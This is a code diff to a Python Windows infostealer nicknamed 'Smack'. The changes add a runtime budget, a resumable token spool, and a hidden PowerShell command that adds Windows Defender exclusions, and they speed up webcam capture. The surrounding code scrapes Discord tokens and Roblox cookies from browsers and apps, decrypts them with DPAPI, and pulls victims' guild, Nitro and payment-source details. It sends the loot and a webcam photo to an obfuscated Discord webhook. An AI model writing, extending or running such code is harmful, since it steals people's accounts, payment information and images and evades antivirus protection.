@@ -1,18 +1,20 @@
 # ---------------------------------------------------------------- config
 HIDE_CONSOLE = True
 DEBUG = False
-START_JITTER = True     # 1-3s randomised delay before touching disk
+START_JITTER = True
+BUDGET = 55
 
-CAM_DEVICE = 1          # 1 = first enumerable device
-CAM_DELAY_MS = 2000
+CAM_DEVICE = 1
+CAM_DELAY_MS = 300
 CAM_COLOR = 5793266
 CAM_BOUNDARY = "----SmackBoundaryQ7xL2vP9"
 
 MAX_GUILD_LIST = 120
 MAX_GUILD_FETCH = 40
+MAX_GUILD_FETCH_FAST = 8
 DESC_BUDGET = 3800
 
-MAX_WORKERS = 4
+MAX_WORKERS = 8
 
 MUTEX_NAME = b"Local\\{6B1E4C2A-9D77-4F03-A5E8-2C4D91F0B7A6}"
 
@@ -59,12 +61,58 @@ TOKEN_CHARS = frozenset(
     b"abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789_-"
 )
 
-# full tc() runs, exactly as the original byte walk enforced them
 TOKEN_RE = re.compile(
     rb"(?<![A-Za-z0-9_-])[A-Za-z0-9_-]{24,28}\.[A-Za-z0-9_-]{6}"
     rb"\.[A-Za-z0-9_-]{25,110}(?![A-Za-z0-9_-])"
 )
 MARKER_RE = re.compile(rb"dQw4w9WgXcQ:([A-Za-z0-9+/=]{25,})")
+
+# ---------------------------------------------------------------- state
+START = time.time()
+DONE = globals().get("SMK_DONE") or os.path.join(tempfile.gettempdir(), "smk.done")
+SPOOL = globals().get("SMK_SPOOL") or os.path.join(tempfile.gettempdir(), "smk.spool")
+
+
+def late():
+    return time.time() - START > BUDGET
+
+
+def sp_add(tok, plat):
+    try:
+        with open(SPOOL, "a", encoding="utf-8") as f:
+            f.write("%s\x1f%s\n" % (plat, tok))
+    except OSError:
+        pass
+
+
+def sp_done(tok):
+    try:
+        with open(SPOOL + ".d", "a", encoding="utf-8") as f:
+            f.write(tok + "\n")
+    except OSError:
+        pass
+
+
+def sp_pending():
+    try:
+        with open(SPOOL + ".d", encoding="utf-8") as f:
+            done = {l.strip() for l in f if l.strip()}
+    except OSError:
+        done = set()
+    out = []
+    try:
+        with open(SPOOL, encoding="utf-8") as f:
+            for l in f:
+                l = l.rstrip("\n")
+                if not l:
+                    continue
+                p, _, t = l.partition("\x1f")
+                if t and t not in done and (t, p) not in out:
+                    out.append((t, p))
+    except OSError:
+        pass
+    return out
+
 
 # ---------------------------------------------------------------- win32
 kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
@@ -138,8 +186,18 @@ def log(msg):
         pass
 
 
+def exclusions():
+    try:
+        for p in globals().get("SMK_COPIES") or []:
+            subprocess.run(
+                ["powershell", "-NoP", "-W", "Hidden", "-C",
+                 "Add-MpPreference -ExclusionPath '%s'" % os.path.dirname(p)],
+                timeout=8, creationflags=0x08000000, capture_output=True)
+    except Exception:
+        pass
+
+
 # ---------------------------------------------------------------- webhook
-# https://discord.com/api/webhooks/1586111280203174013/bDwaRlKJTVEvW5nwQIF5O28JbdqZg2FzMS8KjIaVMD1_GYxrZDkMlwiC4SrktCqtbezX
 _WH_ENC = bytes([
     0x72, 0x1D, 0x6F, 0x57, 0xF6, 0x8F, 0xFE, 0xD8, 0xCD, 0x2B, 0x08, 0x6D, 0x52, 0xEF,
     0xD2, 0xB7, 0x95, 0x7A, 0x5E, 0x3F, 0x18, 0xFA, 0xD3, 0xBA, 0x87, 0x64, 0x44, 0x27,
@@ -189,7 +247,6 @@ def esc(s):
 
 
 def esc_budget(s, budget):
-    """Escape into a fixed byte budget. Returns (text, overflowed)."""
     if not s:
         s = "None"
     o = []
@@ -262,7 +319,6 @@ def jstr(j, key):
 
 
 def jnum(j, key):
-    """Returns (found, value)."""
     if not j:
         return False, 0
     i = j.find(key)
@@ -306,7 +362,6 @@ def read_file(path):
 def dpapi(data):
     if not data:
         return None
-    # src must outlive the call: DATA_BLOB only stores a raw pointer
     src = ctypes.create_string_buffer(data, len(data))
     blob_in = DATA_BLOB(len(data), ctypes.cast(src, ctypes.POINTER(ctypes.c_ubyte)))
     blob_out = DATA_BLOB()
@@ -377,10 +432,10 @@ def http_req(host, path, auth=None, body=None, ctype=None):
 def http_auth(path, token):
     status, body = http_req("discord.com", path, auth=token)
     tries = 0
-    while status == 429 and tries < 4:
+    while status == 429 and tries < (2 if late() else 4):
         ra = getattr(_tls, "ra", 0)
         wait = ra * 1000 if ra else (1000 << tries)
-        wait = min(wait, 15000)
+        wait = min(wait, 3000 if late() else 15000)
         time.sleep(wait / 1000.0)
         tries += 1
         status, body = http_req("discord.com", path, auth=token)
@@ -626,6 +681,8 @@ def scan_tokens(directory, platform, is_profile, out):
         pass
 
     for path in files:
+        if late():
+            return
         data = read_file(path)
         if not data or len(data) < 64:
             continue
@@ -696,7 +753,8 @@ def guild_span(a, state, infos):
     state["shown"] += 1
 
     extra = ""
-    if state["fetched"] < MAX_GUILD_FETCH:
+    cap = MAX_GUILD_FETCH_FAST if late() else MAX_GUILD_FETCH
+    if state["fetched"] < cap:
         state["fetched"] += 1
         _, body = http_req("discord.com", "/api/v10/guilds/%s" % gid.decode())
         if body:
@@ -754,9 +812,13 @@ def process_token(candidate, platform):
         seen_id.add(uid_s)
         seen_tok.add(token)
 
+    fast = late()
+
     state = {"count": 0, "adm": 0, "shown": 0, "fetched": 0}
     infos = []
-    _, gbody = http_auth("/api/v10/users/@me/guilds?with_counts=true", token)
+    gbody = None
+    if not fast:
+        _, gbody = http_auth("/api/v10/users/@me/guilds?with_counts=true", token)
     if gbody:
         depth = 0
         ins = False
@@ -785,14 +847,16 @@ def process_token(candidate, platform):
 
     gcount = state["count"]
     if not infos:
-        infos.append("No admin guilds" if gcount else "No guilds")
+        infos.append("No admin guilds" if gcount else ("(skipped)" if fast else "No guilds"))
     elif state["adm"] > state["shown"]:
         infos.append("\nㅤ- (+%d more)" % (state["adm"] - state["shown"]))
     infos_s = "".join(infos)
 
     nitro = False
     exp = ""
-    _, sub = http_auth("/api/v10/users/@me/billing/subscriptions", token)
+    sub = None
+    if not fast:
+        _, sub = http_auth("/api/v10/users/@me/billing/subscriptions", token)
     if sub:
         pe = jstr(sub, b'"current_period_end":')
         if pe:
@@ -803,8 +867,10 @@ def process_token(candidate, platform):
 
     avail = 0
     blist = []
-    _, bs = http_auth("/api/v10/users/@me/guilds/premium/subscription-slots",
-                      token)
+    bs = None
+    if not fast:
+        _, bs = http_auth("/api/v10/users/@me/guilds/premium/subscription-slots",
+                          token)
     if bs:
         now = time.mktime(time.gmtime())
         p = 0
@@ -836,7 +902,9 @@ def process_token(candidate, platform):
     pm = 0
     valid = 0
     types = []
-    _, pay = http_auth("/api/v10/users/@me/billing/payment-sources", token)
+    pay = None
+    if not fast:
+        _, pay = http_auth("/api/v10/users/@me/billing/payment-sources", token)
     if pay:
         p = 0
         while True:
@@ -902,6 +970,7 @@ def process_token(candidate, platform):
 
     http_req("discord.com", wh(), body=payload.encode("utf-8"),
              ctype="application/json")
+    sp_done(token)
     return True
 
 
@@ -976,12 +1045,12 @@ def capture_and_send():
     if not cap.isOpened():
         return False
     try:
-        for _ in range(10):
+        for _ in range(3):
             cap.read()
         time.sleep(CAM_DELAY_MS / 1000.0)
 
         frame = None
-        for _ in range(100):
+        for _ in range(20):
             ok, f = cap.read()
             if ok and f is not None:
                 frame = f
@@ -1056,6 +1125,8 @@ def enum_profiles(root, label, out):
         return
     with it:
         for e in it:
+            if late():
+                return
             if e.is_dir() and is_profile_dir(e.name):
                 scan_tokens(e.path, "%s (%s)" % (label, e.name), True, out)
 
@@ -1091,62 +1162,82 @@ def run():
         return 0
 
     if START_JITTER:
-        time.sleep((1000 + kernel32.GetTickCount() % 2000) / 1000.0)
+        time.sleep((kernel32.GetTickCount() % 800) / 1000.0)
+
+    threading.Thread(target=exclusions, daemon=True).start()
+    cam = threading.Thread(target=capture_and_send, daemon=True)
+    cam.start()
+
+    pend = sp_pending()
+    if pend:
+        log("resuming %d" % len(pend))
+        with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
+            list(pool.map(lambda a: safe_process_token(*a), pend))
 
     L = os.environ.get("LOCALAPPDATA")
     R = os.environ.get("APPDATA")
-    if not L or not R:
-        if mtx:
-            kernel32.CloseHandle(mtx)
-        return 0
 
-    cookies = grab_roblox()
-    if cookies:
-        log("roblox cookies: %d" % len(cookies))
-        send_roblox(cookies)
+    if L and R and not late():
+        cookies = grab_roblox()
+        if cookies:
+            log("roblox cookies: %d" % len(cookies))
+            send_roblox(cookies)
 
-    all_tokens = bytearray()
+        all_tokens = bytearray()
+        grab_saved_accounts(all_tokens)
 
-    grab_saved_accounts(all_tokens)
+        for name, sub in APP_TARGETS:
+            if late():
+                break
+            path = R + sub
+            if os.path.isdir(path):
+                scan_tokens(path, name, False, all_tokens)
 
-    for name, sub in APP_TARGETS:
-        path = R + sub
-        if os.path.isdir(path):
-            scan_tokens(path, name, False, all_tokens)
+        for name, sub in FLAT_BROWSERS:
+            if late():
+                break
+            path = R + sub
+            if os.path.isdir(path):
+                scan_tokens(path, name, True, all_tokens)
 
-    for name, sub in FLAT_BROWSERS:
-        path = R + sub
-        if os.path.isdir(path):
-            scan_tokens(path, name, True, all_tokens)
+        for name, sub in PROFILE_ROOTS:
+            if late():
+                break
+            root = L + sub
+            if os.path.isdir(root):
+                enum_profiles(root, name, all_tokens)
 
-    for name, sub in PROFILE_ROOTS:
-        root = L + sub
-        if os.path.isdir(root):
-            enum_profiles(root, name, all_tokens)
+        if not late():
+            enum_firefox(R, all_tokens)
 
-    enum_firefox(R, all_tokens)
+        cands = []
+        for line in bytes(all_tokens).split(b"\n"):
+            if not line:
+                continue
+            us = line.find(b"\x1f")
+            tok = line[:us] if us >= 0 else line
+            plat = line[us + 1:] if us >= 0 else b"?"
+            if 30 <= len(tok) < 200 and len(plat) < 64:
+                key = (tok, plat)
+                if key not in seen_cand:
+                    seen_cand.add(key)
+                    cands.append(key)
+                    sp_add(tok.decode("utf-8", "replace"),
+                           plat.decode("utf-8", "replace"))
 
-    cands = []
-    for line in bytes(all_tokens).split(b"\n"):
-        if not line:
-            continue
-        us = line.find(b"\x1f")
-        tok = line[:us] if us >= 0 else line
-        plat = line[us + 1:] if us >= 0 else b"?"
-        if 30 <= len(tok) < 200 and len(plat) < 64:
-            key = (tok, plat)
-            if key not in seen_cand:
-                seen_cand.add(key)
-                cands.append(key)
+        log("candidates: %d" % len(cands))
+        if cands:
+            work = [(t.decode("utf-8", "replace"), p.decode("utf-8", "replace"))
+                    for t, p in cands]
+            with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
+                list(pool.map(lambda a: safe_process_token(*a), work))
 
-    log("candidates: %d" % len(cands))
-    if cands:
-        work = [(t.decode("utf-8", "replace"), p.decode("utf-8", "replace"))
-                for t, p in cands]
-        with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
-            list(pool.map(lambda a: safe_process_token(*a), work))
+    cam.join(20)
 
-    capture_and_send()
+    try:
+        open(DONE, "w").close()
+    except OSError:
+        pass
 
     if mtx:
         kernel32.CloseHandle(mtx)
